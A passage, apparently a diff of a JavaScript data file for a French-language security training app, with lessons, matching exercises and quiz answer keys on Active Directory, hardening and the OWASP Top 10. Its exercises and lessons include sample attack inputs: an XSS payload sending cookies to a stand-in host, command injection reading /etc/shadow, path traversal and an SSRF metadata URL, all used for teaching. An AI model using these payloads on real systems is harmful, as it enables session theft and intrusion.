+{l:1,t:`Active Directory et Kerberos`,b:`<ul><li><strong>AD</strong> : annuaire Microsoft (comptes, groupes, ordinateurs, GPO).</li><li><strong>Kerberos</strong> : le KDC du contrôleur de domaine délivre un <strong>TGT</strong> (ticket d'accès au service de tickets), puis des <strong>tickets de service</strong>. Sensible à la synchronisation horaire (5 minutes par défaut).</li><li><strong>NTLM</strong> : ancien protocole à défi-réponse, à limiter.</li><li><strong>Modèle en tiers</strong> : tier 0 (contrôleurs de domaine), tier 1 (serveurs), tier 2 (postes). Un compte d'un tier ne se connecte jamais à un tier inférieur.</li><li><strong>LAPS</strong> : mots de passe administrateur locaux uniques et gérés.</li><li>Comptes d'administration nominatifs, distincts des comptes bureautiques, utilisés depuis des postes dédiés (PAW).</li></ul>`,k:`Un admin du domaine qui se connecte sur un poste compromis offre ses identifiants.`},
+{l:1,t:`Fédération et protocoles`,b:`<dl class="kv"><dt>SSO</dt><dd>Une authentification pour plusieurs applications.</dd><dt>SAML 2.0</dt><dd>Fédération en XML : le fournisseur d'identité (IdP) émet une assertion pour le fournisseur de service (SP).</dd><dt>OAuth 2.0</dt><dd>Délégation d'autorisation par jetons d'accès et périmètres (scopes).</dd><dt>OpenID Connect</dt><dd>Authentification au-dessus d'OAuth 2.0 (ID token au format JWT).</dd><dt>LDAP</dt><dd>Interrogation d'annuaire (LDAPS pour la version chiffrée).</dd><dt>RADIUS</dt><dd>AAA réseau (Wi-Fi, VPN), UDP, ne chiffre que le mot de passe.</dd><dt>TACACS+</dt><dd>AAA pour l'administration des équipements, TCP, chiffre tout le paquet, sépare les trois A.</dd></dl>`,k:`OAuth autorise, OIDC authentifie.`},
+{l:2,t:`Attaques sur Active Directory`,b:`<ul><li><strong>Kerberoasting</strong> : demander des tickets de service pour des comptes à SPN et casser hors ligne leur mot de passe. Parade : mots de passe longs, comptes de service gérés (gMSA).</li><li><strong>AS-REP roasting</strong> : comptes sans pré-authentification Kerberos. Parade : l'exiger partout.</li><li><strong>Pass-the-Hash / Pass-the-Ticket</strong> : réutiliser une empreinte ou un ticket volé. Parade : tiering, Credential Guard, groupe Protected Users.</li><li><strong>DCSync</strong> : imiter un contrôleur de domaine pour récupérer les empreintes. Parade : surveiller les droits de réplication.</li><li><strong>Golden Ticket</strong> : tickets forgés avec la clé du compte krbtgt. Parade : protéger le tier 0, renouveler deux fois le mot de passe krbtgt après compromission.</li></ul><p>Des outils d'audit comme PingCastle et les points de contrôle AD de l'ANSSI mesurent l'exposition.</p>`,k:`Qui contrôle l'AD contrôle tout le système d'information.`},
+{l:2,t:`PAM, IGA et cycle de vie`,b:`<ul><li><strong>Arrivée, mobilité, départ</strong> : provisionnement et déprovisionnement sans délai ; pas de comptes orphelins.</li><li><strong>Revues d'accès</strong> (attestation) périodiques par les responsables métier ; lutte contre l'accumulation de droits.</li><li><strong>PAM</strong> : coffre-fort des comptes à privilèges, sessions enregistrées, élévation <strong>juste-à-temps</strong>, identifiants éphémères.</li><li><strong>IGA</strong> : gouvernance des identités, rôles et habilitations.</li><li>Comptes de service et identités non humaines (clés d'API, comptes machine) : inventaire, rotation, moindre privilège.</li></ul>`,k:`Le départ d'un collaborateur doit désactiver ses accès le jour même.`}],
+X:[{ty:`pwd`,t:`Testeur de robustesse`,i:`Tapez une phrase de passe d'exemple. N'utilisez jamais un vrai mot de passe ici. Rien n'est enregistré ni envoyé.`},
+{ty:`match`,t:`Le bon protocole`,i:`Quel protocole correspond à chaque besoin ?`,o:[`RADIUS`,`TACACS+`,`SAML`,`OpenID Connect`,`Kerberos`,`LDAP`],it:[[`Authentifier les utilisateurs Wi-Fi en 802.1X`,0],[`Contrôler et tracer les commandes des admins réseau sur les switchs`,1],[`SSO d'entreprise vers une application SaaS par assertions XML`,2],[`Bouton « Se connecter avec... » d'une application mobile`,3],[`Authentification par tickets dans un domaine Windows`,4],[`Interroger l'annuaire pour lister les membres d'un groupe`,5]]}],
+Q:[
+{l:0,q:`Lequel de ces couples constitue une vraie MFA ?`,o:[`Mot de passe + PIN`,`Mot de passe + clé FIDO2`,`Mot de passe + question secrète`,`Deux mots de passe`],a:1,e:`Ce que je sais + ce que je possède.`},
+{l:0,q:`Un TOTP se base sur :`,o:[`Un compteur d'événements`,`L'heure`,`L'adresse IP`,`La biométrie`],a:1,e:`Le HOTP se base sur un compteur.`},
+{l:1,q:`Quel modèle utilise des étiquettes de classification imposées par le système ?`,o:[`DAC`,`MAC`,`RBAC`,`ABAC`],a:1,e:`Mandatory Access Control.`},
+{l:1,q:`Quel protocole AAA chiffre l'intégralité du paquet ?`,o:[`RADIUS`,`TACACS+`,`LDAP`,`Kerberos`],a:1,e:`RADIUS ne chiffre que le mot de passe.`},
+{l:1,q:`OAuth 2.0 sert principalement à :`,o:[`Chiffrer des disques`,`Déléguer une autorisation`,`Remplacer DNS`,`Signer des e-mails`],a:1,e:`L'authentification vient d'OpenID Connect.`},
+{l:1,q:`Dans le modèle en tiers, où sont les contrôleurs de domaine ?`,o:[`Tier 0`,`Tier 1`,`Tier 2`,`Hors modèle`],a:0,e:`Ce qui contrôle l'identité de tout le SI.`},
+{l:1,q:`Un système biométrique de meilleure qualité a un CER :`,o:[`Plus élevé`,`Plus bas`,`Égal à 50 %`,`Sans importance`],a:1,e:`Le point d'égale erreur bas indique une meilleure précision.`},
+{l:2,q:`Quelle attaque cible les comptes de service à SPN pour casser leur mot de passe hors ligne ?`,o:[`Golden Ticket`,`Kerberoasting`,`DCSync`,`Pass-the-Hash`],a:1,e:`Les tickets de service sont chiffrés avec le secret du compte.`},
+{l:2,q:`Accorder des droits d'administration uniquement pour la durée d'une intervention est :`,o:[`L'accès juste-à-temps`,`Le DAC`,`Le SSO`,`La fédération`],a:0,e:`Fonction typique d'une solution PAM.`},
+{l:2,q:`Un ancien salarié se connecte encore au VPN trois mois après son départ. Quel processus a échoué ?`,o:[`Le provisionnement`,`Le déprovisionnement`,`La fédération`,`Le chiffrement`],a:1,e:`La désactivation des accès au départ.`}]},
+
+{id:`systemes`,n:`Vulnérabilités et durcissement`,s:`Gérer les vulnérabilités, durcir Linux, Windows et les terminaux mobiles.`,
+L:[
+{l:0,t:`Correctifs, CVE et CVSS`,b:`<ul><li><strong>CVE</strong> : identifiant public d'une vulnérabilité (CVE-2021-44228, Log4Shell).</li><li><strong>CVSS</strong> : score de 0 à 10 de la sévérité technique.</li><li><strong>EPSS</strong> : probabilité d'exploitation dans les 30 jours.</li><li><strong>KEV</strong> (catalogue de la CISA) : vulnérabilités activement exploitées, à corriger en priorité.</li><li>Veille française : avis et alertes du <strong>CERT-FR</strong>.</li></ul>`,k:`On ne corrige pas ce qu'on ne connaît pas : l'inventaire des actifs vient en premier.`},
+{l:1,t:`Le cycle de gestion des vulnérabilités`,b:`<ol><li><strong>Identifier</strong> : scans (authentifiés ou non, avec ou sans agent), tests d'intrusion, revues de code, bug bounty, veille (OSINT, ISAC, flux de menaces).</li><li><strong>Analyser</strong> : confirmer (faux positifs, faux négatifs), prioriser (CVSS, EPSS, KEV, exposition, criticité de l'actif).</li><li><strong>Remédier</strong> : correctif, mesure compensatoire, segmentation, assurance, ou exception formelle.</li><li><strong>Valider</strong> : nouveau scan, audit, vérification.</li><li><strong>Rendre compte</strong> : indicateurs, tendances.</li></ol><p>Un scan <strong>authentifié</strong> voit beaucoup plus de vulnérabilités (versions des logiciels installés).</p>`,k:`Prioriser par le risque réel, pas seulement par le score CVSS.`,x:`Security+ 4.3 et CISSP domaine 6.`},
+{l:1,t:`Types de vulnérabilités`,b:`<ul><li><strong>Mémoire</strong> : dépassement de tampon, injection en mémoire.</li><li><strong>Concurrence</strong> : condition de course, TOCTOU (temps de vérification différent du temps d'utilisation).</li><li><strong>Micrologiciel</strong> (firmware) et matériel en fin de vie (EOL) ou ancien.</li><li><strong>Virtualisation</strong> : évasion de VM, réutilisation de ressources.</li><li><strong>Chaîne d'approvisionnement</strong> : logiciel, matériel, prestataire.</li><li><strong>Mauvaise configuration</strong> : services inutiles, comptes par défaut.</li><li><strong>Mobile</strong> : installation hors magasin (sideloading), jailbreak ou root.</li><li><strong>Zero-day</strong> : vulnérabilité inconnue de l'éditeur, sans correctif.</li></ul>`,k:`Un système en fin de vie ne reçoit plus de correctifs : il faut l'isoler ou le remplacer.`},
+{l:1,t:`Durcir un serveur Linux`,b:`<ul><li>SSH par clé, <code>PermitRootLogin no</code>, <code>PasswordAuthentication no</code>.</li><li><code>sudo</code> avec des droits ciblés plutôt que le compte root.</li><li>Désactiver les services inutiles (<code>systemctl list-unit-files --state=enabled</code>).</li><li>Pare-feu local (nftables, ufw, firewalld).</li><li>Journalisation : journald, <code>auditd</code>, envoi vers un serveur central.</li><li>Mises à jour de sécurité automatiques ; SELinux ou AppArmor actifs.</li><li>Permissions : pas de fichiers inscriptibles par tous, attention aux binaires SUID.</li></ul>`,k:`Le guide de configuration GNU/Linux de l'ANSSI est une bonne base.`},
+{l:1,t:`Durcir Windows`,b:`<ul><li>GPO de sécurité (mots de passe, verrouillage, restrictions).</li><li><strong>BitLocker</strong> avec TPM.</li><li>Defender ou un EDR, avec protection contre la falsification.</li><li>Contrôle applicatif : AppLocker ou WDAC.</li><li>Désactiver SMBv1, LLMNR et NetBIOS lorsque c'est possible.</li><li>Pas de droits d'administration locaux pour les utilisateurs.</li><li>Audit avancé : 4624 (connexion réussie), 4625 (échec), 4688 (processus), 4720 (création de compte), 1102 (journal effacé).</li></ul>`,k:`Un poste sans droits d'administration local résiste à une grande partie des malwares.`},
+{l:2,t:`Baselines, terminaux et mobiles`,b:`<ul><li><strong>CIS Benchmarks</strong> et <strong>guides ANSSI</strong> : configurations de référence vérifiables par script.</li><li><strong>Gestion de configuration</strong> (Ansible, GPO, Intune) : appliquer et détecter les dérives.</li><li><strong>Démarrage sécurisé</strong> (Secure Boot, démarrage mesuré), TPM, chiffrement complet du disque.</li><li><strong>EDR</strong> : détection comportementale, isolement à distance.</li><li><strong>Mobiles</strong> : MDM, modèles BYOD (appareil personnel), COPE (appareil d'entreprise à usage personnel autorisé), CYOD (choix dans un catalogue) ; conteneurisation, effacement à distance.</li><li><strong>Sauvegardes immuables</strong> ou déconnectées, restaurations testées.</li></ul>`,k:`Une sauvegarde jamais restaurée est une hypothèse, pas une sauvegarde.`}],
+X:[{ty:`match`,t:`Journaux Windows`,i:`Associez chaque identifiant d'événement à sa signification.`,o:[`Ouverture de session réussie`,`Échec d'ouverture de session`,`Création d'un compte`,`Privilèges spéciaux attribués`,`Journal d'audit effacé`,`Création d'un processus`],it:[[`4624`,0],[`4625`,1],[`4720`,2],[`4672`,3],[`1102`,4],[`4688`,5]]},
+{ty:`match`,t:`Remédier ou compenser ?`,i:`Quelle réponse est la plus adaptée ?`,o:[`Appliquer le correctif`,`Mesure compensatoire`,`Exception temporaire documentée`,`Remplacer le système`],it:[[`Correctif éditeur disponible et testé pour un serveur web`,0],[`Automate industriel sans correctif possible, à isoler`,1],[`Correctif prévu dans 15 jours, risque faible, validé par la direction`,2],[`Windows Server 2008 en production, plus aucun support`,3]]}],
+Q:[
+{l:0,q:`Que mesure le score CVSS ?`,o:[`La sévérité technique`,`Le prix`,`La vitesse du réseau`,`Le nombre d'utilisateurs`],a:0,e:`De 0 à 10.`},
+{l:1,q:`Quel scan détecte le plus de vulnérabilités logicielles sur un serveur ?`,o:[`Non authentifié`,`Authentifié`,`Ping`,`Passif`],a:1,e:`Il voit les versions installées et la configuration.`},
+{l:1,q:`Un scanner signale une faille qui n'existe pas. C'est :`,o:[`Un faux négatif`,`Un faux positif`,`Un zero-day`,`Un vrai positif`],a:1,e:`À confirmer manuellement.`},
+{l:1,q:`Une condition de course entre vérification et utilisation d'une ressource s'appelle :`,o:[`Buffer overflow`,`TOCTOU`,`XSS`,`Sideloading`],a:1,e:`Time-of-check to time-of-use.`},
+{l:1,q:`Quelle option SSH interdit la connexion directe en root ?`,o:[`PermitRootLogin no`,`AllowRoot false`,`RootAccess off`,`DenyAdmin yes`],a:0,e:`Dans /etc/ssh/sshd_config.`},
+{l:1,q:`Quel événement Windows doit alerter immédiatement ?`,o:[`4624`,`1102`,`4688`,`7036`],a:1,e:`L'effacement du journal d'audit.`},
+{l:1,q:`Quel catalogue liste les vulnérabilités activement exploitées ?`,o:[`CVSS`,`KEV de la CISA`,`OWASP`,`CWE`],a:1,e:`À traiter en priorité.`},
+{l:2,q:`Le modèle où l'entreprise fournit l'appareil mais autorise un usage personnel est :`,o:[`BYOD`,`COPE`,`CYOD`,`VDI`],a:1,e:`Corporate-Owned, Personally Enabled.`},
+{l:2,q:`Quelle est la meilleure preuve qu'une sauvegarde est utile ?`,o:[`Son volume`,`Un test de restauration réussi`,`Le prix du stockage`,`Sa fréquence`],a:1,e:`Seule la restauration prouve la sauvegarde.`},
+{l:2,q:`Quel composant matériel stocke les clés de BitLocker et mesure le démarrage ?`,o:[`HSM`,`TPM`,`GPU`,`NIC`],a:1,e:`Le Trusted Platform Module.`}]},
+
+{id:`owasp`,n:`OWASP et sécurité applicative`,s:`Le Top 10 2025 catégorie par catégorie, l'API Top 10, ASVS, WSTG, SAMM, le Top 10 LLM et le développement sécurisé.`,
+L:[
+{l:0,t:`Comment une application web est attaquée`,b:`<ul><li>Le navigateur envoie des <strong>requêtes HTTP</strong> (GET, POST, PUT, DELETE) ; le serveur répond avec un <strong>code</strong> (200 OK, 301 redirection, 403 interdit, 404 introuvable, 500 erreur serveur).</li><li>Les <strong>cookies</strong> portent souvent l'identifiant de session : le voler, c'est voler la session.</li><li>La <strong>politique de même origine</strong> (SOP) empêche un site de lire les réponses d'un autre ; <strong>CORS</strong> l'assouplit de façon contrôlée.</li><li><strong>Toute donnée venant du client est non fiable</strong> : formulaires, URL, en-têtes, cookies, fichiers.</li></ul>`,k:`Valider côté serveur, toujours. La validation dans le navigateur n'est qu'un confort.`},
+{l:0,t:`L'OWASP et ses projets`,b:`<p>L'<strong>OWASP</strong> (Open Worldwide Application Security Project) est une fondation ouverte qui publie gratuitement des référentiels et des outils :</p><dl class="kv"><dt>Top 10</dt><dd>Les risques majeurs des applications web (édition 2025).</dd><dt>API Security Top 10</dt><dd>Les risques propres aux API (édition 2023).</dd><dt>Top 10 LLM</dt><dd>Les risques des applications d'IA générative.</dd><dt>ASVS</dt><dd>Exigences vérifiables de sécurité applicative, en trois niveaux.</dd><dt>WSTG</dt><dd>Guide méthodologique de test de sécurité web.</dd><dt>SAMM</dt><dd>Modèle de maturité du développement sécurisé.</dd><dt>Cheat Sheet Series</dt><dd>Fiches pratiques par sujet (sessions, mots de passe, XSS...).</dd><dt>Juice Shop</dt><dd>Application volontairement vulnérable pour s'entraîner.</dd></dl>`,k:`Le Top 10 est un document de sensibilisation, pas une liste de contrôle exhaustive : pour vérifier, on utilise l'ASVS.`},
+{l:1,t:`Le Top 10 2025 et ce qui a changé depuis 2021`,b:`<dl class="kv"><dt>A01:2025</dt><dd>Contrôle d'accès défaillant (inchangé, absorbe désormais la SSRF).</dd><dt>A02:2025</dt><dd>Mauvaise configuration de sécurité (était A05).</dd><dt>A03:2025</dt><dd>Défaillances de la chaîne d'approvisionnement logicielle (nouveau, élargit « composants vulnérables »).</dd><dt>A04:2025</dt><dd>Défaillances cryptographiques (était A02).</dd><dt>A05:2025</dt><dd>Injection (était A03).</dd><dt>A06:2025</dt><dd>Conception non sécurisée (était A04).</dd><dt>A07:2025</dt><dd>Défaillances d'authentification.</dd><dt>A08:2025</dt><dd>Défaillances d'intégrité des logiciels ou des données.</dd><dt>A09:2025</dt><dd>Défaillances de journalisation et d'alerte.</dd><dt>A10:2025</dt><dd>Mauvaise gestion des conditions exceptionnelles (nouveau).</dd></dl><p>Le classement s'appuie sur l'analyse de plusieurs millions d'applications et d'environ 175 000 CVE, complétée par une enquête auprès des praticiens.</p>`,k:`2025 met l'accent sur les causes racines : configuration, chaîne d'approvisionnement, gestion des erreurs.`,x:`Beaucoup de supports de cours citent encore l'édition 2021 : sachez passer de l'une à l'autre.`},
+{l:1,t:`A01 : contrôle d'accès défaillant (et SSRF)`,b:`<p><strong>Exemples</strong> :</p><ul><li><strong>IDOR</strong> : changer <code>/facture?id=1043</code> en <code>1044</code> et voir la facture d'un autre client.</li><li>Élévation <strong>verticale</strong> (utilisateur vers admin) ou <strong>horizontale</strong> (vers un autre utilisateur).</li><li>Accès direct à des pages non liées (navigation forcée), API sans contrôle sur PUT ou DELETE.</li><li>Manipulation de jeton (JWT non vérifié), CORS trop permissif.</li><li><strong>SSRF</strong> : le serveur est amené à appeler une URL choisie par l'attaquant (par exemple les métadonnées cloud <code>169.254.169.254</code>).</li></ul><p><strong>Prévention</strong> : refus par défaut côté serveur ; contrôle de propriété à chaque objet ; contrôles centralisés et réutilisés ; CORS minimal ; journaliser les refus ; limiter le débit. Contre la SSRF : liste blanche des destinations, blocage des adresses internes et de métadonnées, segmentation réseau.</p>`,k:`Chaque requête doit vérifier « cet utilisateur a-t-il le droit d'agir sur cet objet ? ».`},
+{l:1,t:`A02 et A03 : configuration et chaîne d'approvisionnement`,b:`<p><strong>A02, mauvaise configuration</strong> : comptes par défaut, listage des répertoires, messages d'erreur détaillés, fonctionnalités inutiles, stockage cloud ouvert, en-têtes de sécurité absents, analyse XML acceptant les entités externes (XXE).</p><p>En-têtes utiles : <code>Content-Security-Policy</code>, <code>Strict-Transport-Security</code> (HSTS), <code>X-Content-Type-Options: nosniff</code>, <code>frame-ancestors</code> contre le clickjacking.</p><p><strong>A03, chaîne d'approvisionnement logicielle</strong> : dépendances vulnérables ou abandonnées, paquets piégés par typosquatting, confusion de dépendances, pipeline CI/CD compromis, outils de build non maîtrisés.</p><p><strong>Prévention</strong> : inventaire et <strong>SBOM</strong>, analyse de composition (<strong>SCA</strong>), dépôts de confiance, versions figées, signature et vérification des artefacts, durcissement du pipeline (moindre privilège, revue obligatoire), suivi des avis de sécurité.</p>`,k:`Votre application contient surtout du code que vous n'avez pas écrit.`},
+{l:1,t:`A04 et A05 : cryptographie et injection`,b:`<p><strong>A04, défaillances cryptographiques</strong> : données sensibles en clair (stockage ou transit), algorithmes faibles (MD5, SHA-1, DES), clés en dur dans le code, vecteurs d'initialisation réutilisés, absence de HSTS, mots de passe hachés sans sel.</p><p><strong>A05, injection</strong> : une donnée est interprétée comme une commande.</p><ul><li><strong>SQL</strong> : <code>' OR '1'='1</code>. Parade : requêtes préparées.</li><li><strong>Commande système</strong> : <code>; cat /etc/passwd</code>. Parade : éviter les appels au shell, listes blanches.</li><li><strong>XSS</strong> (réfléchie, stockée, DOM) : <code>&lt;script&gt;</code> exécuté chez la victime. Parade : encodage des sorties selon le contexte, CSP, cookies HttpOnly.</li><li>Aussi : NoSQL, LDAP, gabarits côté serveur.</li></ul>`,k:`Ne jamais construire une requête ou une page en concaténant une saisie utilisateur.`},
+{l:1,t:`A06 et A07 : conception et authentification`,b:`<p><strong>A06, conception non sécurisée</strong> : la faille est dans la logique, pas dans le code. Exemples : réinitialisation de mot de passe par question devinable, absence de limite sur un achat de billets, logique métier contournable.</p><p><strong>Prévention</strong> : modélisation des menaces (STRIDE), cas d'abus, patrons de conception sécurisés, tests unitaires et d'intégration des scénarios d'abus.</p><p><strong>A07, défaillances d'authentification</strong> : bourrage d'identifiants (credential stuffing), force brute, mots de passe faibles ou par défaut, récupération de compte fragile, identifiant de session dans l'URL, session non invalidée à la déconnexion, fixation de session.</p><p><strong>Prévention</strong> : MFA, vérification des mots de passe contre les listes de fuites, limitation des tentatives, régénération de l'identifiant de session à la connexion, expiration, cookies <code>Secure</code>, <code>HttpOnly</code>, <code>SameSite</code>.</p>`,k:`Une conception non sécurisée ne se corrige pas par une implémentation parfaite.`},
+{l:1,t:`A08, A09 et A10 : intégrité, journalisation, exceptions`,b:`<p><strong>A08, intégrité des logiciels ou des données</strong> : mises à jour non signées, désérialisation de données non fiables, objets modifiables côté client sans contrôle, extensions et CDN non vérifiés. Parade : signatures, contrôles d'intégrité (SRI), désérialisation sûre.</p><p><strong>A09, journalisation et alerte</strong> : échecs de connexion, refus d'accès et erreurs de validation non journalisés ; journaux non surveillés ou effaçables ; pas d'alerte. Parade : journaliser les événements de sécurité avec contexte, protéger leur intégrité, ne pas y écrire de données sensibles, alerter et tester les alertes.</p><p><strong>A10, mauvaise gestion des conditions exceptionnelles</strong> : erreurs non gérées, comportement « ouvert en cas d'échec » (fail-open), messages d'erreur révélant des informations, transaction interrompue laissant un état incohérent. Parade : <strong>échouer de façon sécurisée</strong> (fail-closed), gestion centralisée des erreurs, annulation des transactions, limites de ressources, tests des cas limites.</p>`,k:`Quand quelque chose échoue, l'application doit refuser, pas laisser passer.`},
+{l:2,t:`OWASP API Security Top 10 (2023)`,b:`<dl class="kv"><dt>API1</dt><dd>Autorisation défaillante au niveau objet (BOLA).</dd><dt>API2</dt><dd>Authentification défaillante.</dd><dt>API3</dt><dd>Autorisation défaillante au niveau des propriétés d'objet (BOPLA : exposition excessive ou affectation de masse).</dd><dt>API4</dt><dd>Consommation de ressources sans limite.</dd><dt>API5</dt><dd>Autorisation défaillante au niveau fonction (BFLA).</dd><dt>API6</dt><dd>Accès sans restriction à des flux métier sensibles.</dd><dt>API7</dt><dd>SSRF.</dd><dt>API8</dt><dd>Mauvaise configuration de sécurité.</dd><dt>API9</dt><dd>Mauvaise gestion de l'inventaire (versions anciennes exposées).</dd><dt>API10</dt><dd>Consommation non sûre d'API tierces.</dd></dl>`,k:`Dans les API, l'autorisation (objet, propriété, fonction) occupe trois places du classement.`},
+{l:2,t:`ASVS, WSTG, SAMM et cycle de développement sécurisé`,b:`<ul><li><strong>ASVS</strong> : exigences vérifiables en trois niveaux (L1 de base, L2 pour la plupart des applications, L3 pour les plus critiques) ; la version 5.0 a été publiée en 2025.</li><li><strong>WSTG</strong> : méthodologie de test (collecte d'informations, configuration, identités, authentification, autorisation, sessions, validation des entrées, erreurs, cryptographie, logique métier, client).</li><li><strong>SAMM</strong> : maturité sur cinq fonctions (gouvernance, conception, implémentation, vérification, opérations).</li><li><strong>Outils</strong> : SAST (analyse statique du code), DAST (test de l'application en fonctionnement), IAST (instrumentation), SCA (dépendances), détection de secrets, fuzzing.</li><li><strong>STRIDE</strong> : usurpation (Spoofing), altération (Tampering), répudiation, divulgation d'information, déni de service, élévation de privilèges.</li><li><strong>SDLC sécurisé</strong> : exigences, conception, développement, tests, déploiement, maintenance, retrait ; en cascade, agile ou DevOps.</li></ul>`,k:`Corriger une faille en conception coûte bien moins cher qu'en production.`,x:`CISSP domaine 8 : SDLC, modèles de maturité et tests de sécurité logicielle.`},
+{l:2,t:`OWASP Top 10 pour les applications LLM`,b:`<dl class="kv"><dt>LLM01</dt><dd>Injection de prompt (directe ou indirecte, via un document ou une page).</dd><dt>LLM02</dt><dd>Divulgation d'informations sensibles.</dd><dt>LLM03</dt><dd>Chaîne d'approvisionnement (modèles, jeux de données, extensions).</dd><dt>LLM04</dt><dd>Empoisonnement des données et du modèle.</dd><dt>LLM05</dt><dd>Traitement non sûr des sorties (sortie du modèle injectée telle quelle dans une page ou une commande).</dd><dt>LLM06</dt><dd>Autonomie excessive (agents aux droits trop larges).</dd><dt>LLM07</dt><dd>Fuite du prompt système.</dd><dt>LLM08</dt><dd>Faiblesses des vecteurs et embeddings (RAG).</dd><dt>LLM09</dt><dd>Désinformation.</dd><dt>LLM10</dt><dd>Consommation sans limite.</dd></dl><p>Principes : traiter les sorties du modèle comme non fiables, moindre privilège pour les outils de l'agent, validation humaine des actions sensibles, cloisonnement des données.</p>`,k:`Un LLM connecté à des outils hérite de tous les risques de ces outils.`}],
+X:[{ty:`match`,t:`Reconnaître l'attaque`,i:`Identifiez la vulnérabilité visée par chaque saisie malveillante.`,o:[`Injection SQL`,`XSS`,`Path traversal`,`Injection de commande`,`SSRF`],it:[[`admin' --`,0],[`<script>fetch('//x.io?c='+document.cookie)<\/script>`,1],[`../../../../etc/passwd`,2],[`127.0.0.1; cat /etc/shadow`,3],[`url=http://169.254.169.254/latest/meta-data/`,4]]},
+{ty:`match`,t:`De 2021 à 2025`,i:`Où se trouve chaque catégorie 2021 dans l'édition 2025 ?`,o:[`A01:2025`,`A02:2025`,`A03:2025`,`A04:2025`,`A05:2025`,`A06:2025`],it:[[`A05:2021 Mauvaise configuration`,1],[`A03:2021 Injection`,4],[`A10:2021 SSRF`,0],[`A02:2021 Défaillances cryptographiques`,3],[`A04:2021 Conception non sécurisée`,5],[`A06:2021 Composants vulnérables et obsolètes`,2]]},
+{ty:`match`,t:`Risques d'API`,i:`Associez chaque constat à sa catégorie de l'API Top 10.`,o:[`API1 BOLA`,`API3 BOPLA`,`API4 Ressources`,`API5 BFLA`,`API9 Inventaire`],it:[[`GET /api/factures/1043 renvoie la facture d'un autre client`,0],[`PATCH /api/profil avec {"role":"admin"} est accepté`,1],[`Aucune limite de taille sur les fichiers envoyés`,2],[`Un utilisateur standard appelle DELETE /api/admin/users/12 avec succès`,3],[`L'ancienne version /v1, non documentée, reste exposée`,4]]}],
+Q:[
+{l:0,q:`Les données envoyées par le navigateur sont :`,o:[`Toujours fiables`,`Non fiables et à valider côté serveur`,`Chiffrées automatiquement`,`Ignorées`],a:1,e:`L'utilisateur contrôle tout ce qui part de son navigateur.`},
+{l:0,q:`Quel projet OWASP fournit des exigences vérifiables pour auditer une application ?`,o:[`Top 10`,`ASVS`,`Juice Shop`,`SAMM`],a:1,e:`Le Top 10 sensibilise ; l'ASVS sert à vérifier.`},
+{l:1,q:`Quelle catégorie est en tête du Top 10 2025 ?`,o:[`Injection`,`Contrôle d'accès défaillant`,`Mauvaise configuration`,`Défaillances cryptographiques`],a:1,e:`Elle reste n°1 depuis 2021.`},
+{l:1,q:`Quelles sont les deux nouvelles catégories du Top 10 2025 ?`,o:[`SSRF et XXE`,`Chaîne d'approvisionnement logicielle et conditions exceptionnelles`,`Injection et XSS`,`Journalisation et cryptographie`],a:1,e:`A03 et A10.`},
+{l:1,q:`Où est classée la SSRF dans l'édition 2025 ?`,o:[`A10, comme en 2021`,`Intégrée à A01 Contrôle d'accès défaillant`,`Supprimée`,`A05 Injection`],a:1,e:`Elle a été fusionnée dans A01.`},
+{l:1,q:`Meilleure parade contre l'injection SQL ?`,o:[`Masquer les erreurs`,`Requêtes préparées`,`CAPTCHA`,`HTTPS`],a:1,e:`Les paramètres ne sont jamais interprétés comme du SQL.`},
+{l:1,q:`Quel en-tête limite l'impact d'une faille XSS ?`,o:[`Content-Security-Policy`,`Content-Length`,`Accept-Language`,`Server`],a:0,e:`La CSP restreint les sources de scripts.`},
+{l:1,q:`Changer l'identifiant dans l'URL donne accès aux données d'un autre client. C'est :`,o:[`Une XSS`,`Une IDOR (contrôle d'accès défaillant)`,`Un CSRF`,`Une injection SQL`],a:1,e:`Référence directe non sécurisée à un objet.`},
+{l:1,q:`Quel attribut de cookie empêche JavaScript de le lire ?`,o:[`Secure`,`HttpOnly`,`SameSite`,`Domain`],a:1,e:`Secure impose HTTPS, SameSite limite les envois intersites.`},
+{l:1,q:`Une application qui laisse passer la requête quand le service d'autorisation ne répond pas relève de :`,o:[`A10 Mauvaise gestion des conditions exceptionnelles`,`A05 Injection`,`A04 Cryptographie`,`A09 Journalisation`],a:0,e:`C'est un comportement fail-open.`},
+{l:2,q:`Dans l'API Top 10, BOLA désigne :`,o:[`Une injection`,`Une autorisation défaillante au niveau objet`,`Un déni de service`,`Une mauvaise configuration`],a:1,e:`API1:2023, l'équivalent de l'IDOR.`},
+{l:2,q:`Quel outil analyse le code source sans l'exécuter ?`,o:[`DAST`,`SAST`,`IAST`,`WAF`],a:1,e:`Le DAST teste l'application en fonctionnement.`},
+{l:2,q:`Dans STRIDE, le « R » correspond à :`,o:[`Ransomware`,`Répudiation`,`Reconnaissance`,`Réplication`],a:1,e:`Spoofing, Tampering, Repudiation, Information disclosure, DoS, Elevation of privilege.`},
+{l:2,q:`Un document piégé amène un assistant IA à exfiltrer des données. C'est :`,o:[`LLM01 Injection de prompt indirecte`,`LLM09 Désinformation`,`LLM10 Consommation sans limite`,`A04 Cryptographie`],a:0,e:`L'instruction malveillante arrive par une source externe.`}]}
+);
+
+</script>
+<script>
+(window.PC=window.PC||{T:[]}).T.push(
+{id:`attaques`,n:`Menaces et attaques`,s:`Acteurs, vecteurs, ingénierie sociale, malwares, attaques réseau et indicateurs de compromission.`,
+L:[
+{l:0,t:`Phishing et ingénierie sociale`,b:`<p>L'attaquant manipule une personne plutôt qu'une machine, en jouant sur l'urgence, l'autorité, la peur, la curiosité ou la confiance.</p><dl class="kv"><dt>Phishing</dt><dd>Message de masse imitant un service connu.</dd><dt>Spear phishing</dt><dd>Message ciblé ; whaling si la cible est un dirigeant.</dd><dt>Smishing / vishing</dt><dd>Par SMS / par téléphone (y compris voix clonée par IA).</dd><dt>BEC / arnaque au président</dt><dd>Usurpation d'un dirigeant ou d'un fournisseur pour obtenir un virement.</dd><dt>Prétexte</dt><dd>Scénario inventé pour obtenir une information.</dd><dt>Point d'eau</dt><dd>Piéger un site fréquenté par les cibles.</dd><dt>Typosquatting</dt><dd>Domaine qui ressemble au vrai (micros0ft.com).</dd><dt>Talonnage</dt><dd>Entrer derrière quelqu'un dans une zone protégée.</dd></dl><p>En cas de doute : vérifier par un autre canal connu, signaler. En France : 17Cyber et cybermalveillance.gouv.fr.</p>`,k:`Signaler un clic rapidement vaut mieux que le cacher.`},
